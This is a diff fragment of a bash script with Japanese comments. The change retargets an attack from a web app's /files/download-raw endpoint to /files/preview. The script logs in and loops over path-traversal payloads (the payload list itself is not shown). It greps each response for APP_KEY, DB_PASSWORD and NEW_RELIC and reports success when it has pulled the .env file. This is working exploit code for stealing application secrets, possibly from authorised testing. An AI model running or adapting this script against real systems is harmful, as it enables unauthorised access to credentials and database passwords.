@@ -14,10 +14,10 @@ login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
 
 # 通常のファイルダウンロードで動作確認
-log "エンドポイント確認: /files/download-raw..."
+log "エンドポイント確認: /files/preview..."
 STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
     -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    "$BASE_URL/files/download-raw?path=nonexistent.txt")
+    "$BASE_URL/files/preview?path=nonexistent.txt")
 ok "存在しないファイル: HTTP $STATUS"
 sleep_delay
 
@@ -38,10 +38,10 @@ PAYLOADS=(
 log "パストラバーサルペイロードを試行..."
 for PAYLOAD in "${PAYLOADS[@]}"; do
     RESP=$(curl -s -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-        "$BASE_URL/files/download-raw?path=${PAYLOAD}")
+        "$BASE_URL/files/preview?path=${PAYLOAD}")
     HTTP_CODE=$(curl -s -o /dev/null -w "%{http_code}" \
         -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-        "$BASE_URL/files/download-raw?path=${PAYLOAD}")
+        "$BASE_URL/files/preview?path=${PAYLOAD}")
 
     if echo "$RESP" | grep -q "APP_KEY\|DB_PASSWORD\|NEW_RELIC"; then
         ok "!!! .env ファイル取得成功: payload='$PAYLOAD' !!!"
